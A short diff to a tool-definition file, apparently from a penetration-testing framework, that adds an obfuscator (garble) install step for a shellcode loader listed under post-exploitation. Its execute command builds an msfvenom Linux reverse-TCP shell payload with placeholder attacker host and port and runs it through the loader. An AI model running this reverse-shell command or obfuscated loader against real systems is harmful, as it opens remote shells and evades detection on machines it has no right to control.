@@ -21,7 +21,7 @@ tool:
   name: gomulti_loader_linux
   repo_url: https://github.com/grisuno/gomulti_loader.git
   install_path: external/.exploit/gomulti_loader
-  install_command: make linux
+  install_command: command -v garble >/dev/null || go install mvdan.cc/garble@latest ; export PATH="$PATH:$(go env GOPATH)/bin" ; make linux
   execute_command: msfvenom -p linux/x64/shell_reverse_tcp LHOST={lhost} LPORT={lport}
     -f c -o shellcode_test.txt ; ./loader_linux -shellcode shellcode_test.txt
 category: 04. Post-Exploitation
